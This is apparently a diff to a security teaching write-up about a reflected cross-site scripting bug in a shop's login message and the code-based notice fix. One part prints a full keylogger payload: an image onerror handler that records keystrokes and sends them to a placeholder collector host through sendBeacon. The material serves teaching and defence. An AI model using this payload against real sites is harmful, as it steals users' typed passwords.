@@ -87,7 +87,8 @@ The trace shows `blocked by CSP: Loading the script 'http://{{collector}}/k.js' 
 collector got nothing: `k.js` is on another origin, and the policy allows scripts only from the shop.
 But the notice is still printed raw, and `'unsafe-inline'` allows every inline script and event
 handler. So the attacker writes the keylogger into the link itself, as an `onerror` handler (with
-`window.`: inside a handler, a bare `addEventListener` is the image's own):
+`window.`: inside a handler, a bare `addEventListener` is the image's own). The `%20`s in this link,
+including the one inside `'%20'`, are spaces once the shop decodes the link:
 
 ```victim-bot
 erik-follows-link login?msg=Your%20session%20has%20expired.%20Please%20sign%20in%20again.<img%20src=x%20onerror="let%20b='';window.addEventListener('keydown',e=>{b=b.concat(e.key.length>1?'%20':e.key)},true);window.addEventListener('submit',()=>navigator.sendBeacon('//{{collector}}/k',b),true)">
@@ -129,8 +130,15 @@ knows, encoded:
 
 ```ts
 const NOTICES: Record<string, string> = { expired: "Your session has expired. Please sign in again." };
-return msg !== undefined && Object.hasOwn(NOTICES, msg) ? html`${NOTICES[msg]}` : undefined;
-strictCsp(presenterOrigin),
+export const fixed: ModeFactory = (deps) =>
+  keyloggerRouter(
+    deps,
+    (req) => {
+      const msg = msgOf(req);
+      return msg !== undefined && Object.hasOwn(NOTICES, msg) ? html`${NOTICES[msg]}` : undefined;
+    },
+    strictCsp(presenterOrigin),
+  );
 ```
 
 - **Show messages by code, never echo text.** `login?msg=expired` picks a sentence the shop wrote; any
